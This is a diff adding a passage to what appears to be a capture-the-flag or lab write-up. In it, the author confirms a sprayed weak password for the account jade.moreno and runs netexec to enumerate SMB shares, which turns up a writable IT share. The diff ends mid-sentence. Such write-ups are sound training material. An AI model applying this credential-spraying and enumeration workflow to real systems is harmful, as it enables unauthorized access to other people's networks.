@@ -175,5 +175,22 @@ Ill grab some of the weak passwords, according to the PDF there is no account lo
 SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  [+] EC2AMAZ-KQH42LS\jade.moreno:Winter2026 
 ```
 
-I have compromis
+I have compromised `jade.moreno`
+
+# Access as `jade.moreno`
+
+```python
+❯❯❯ nxc smb sideload.hsm -u jade.moreno -p 'Winter2026' --shares
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  [*] Windows 11 / Server 2025 Build 26100 x64 (name:EC2AMAZ-KQH42LS) (domain:EC2AMAZ-KQH42LS) (signing:False) (SMBv1:False)
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  [+] EC2AMAZ-KQH42LS\jade.moreno:Winter2026 
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  [*] Enumerated shares
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  Share           Permissions     Type       Remark
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  -----           -----------     ----       ------
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  ADMIN$                          DISKTREE   Remote Admin
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  C$                              DISKTREE   Default share
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  IPC$            READ            IPC        Remote IPC
+SMB         10.0.26.97      445    EC2AMAZ-KQH42LS  IT              READ,WRITE      DISKTREE  
+```
+
+I have wr
 
